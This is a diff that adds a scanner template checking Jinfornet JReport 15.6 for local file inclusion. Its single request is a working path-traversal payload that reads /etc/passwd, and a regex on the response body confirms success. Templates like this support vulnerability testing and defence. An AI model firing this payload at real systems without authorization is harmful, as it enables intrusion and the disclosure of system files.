@@ -1,0 +1,23 @@
+id: jinfornet-jreport-lfi
+info:
+  name: Jinfornet Jreport 15.6 - Local File Inclusion
+  severity: high
+  tags:
+  - jreport
+  - jinfornet
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
